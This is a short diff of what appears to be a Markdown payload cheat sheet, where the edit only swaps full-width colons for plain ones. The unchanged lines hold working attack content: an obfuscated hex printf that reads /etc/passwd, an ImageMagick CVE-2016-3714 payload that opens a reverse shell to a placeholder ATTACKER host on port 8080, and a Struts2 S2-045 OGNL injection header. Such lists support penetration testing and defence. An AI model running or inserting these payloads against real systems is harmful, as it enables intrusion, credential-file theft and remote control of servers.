@@ -107,7 +107,7 @@ $(printf "\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64")
 
 #### Framework/Component Vulnerability Payloads
 
-**ImageMagick (CVE-2016-3714)**：
+**ImageMagick (CVE-2016-3714)**:
 
 ```
 push graphic-context
@@ -116,7 +116,7 @@ fill 'url(https://example.com/"|bash -i >& /dev/tcp/ATTACKER/8080 0>&1 &")'
 pop graphic-context
 ```
 
-**Struts2 S2-045**：
+**Struts2 S2-045**:
 
 ```
 Content-Type: %{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Test',123*123)}.multipart/form-data
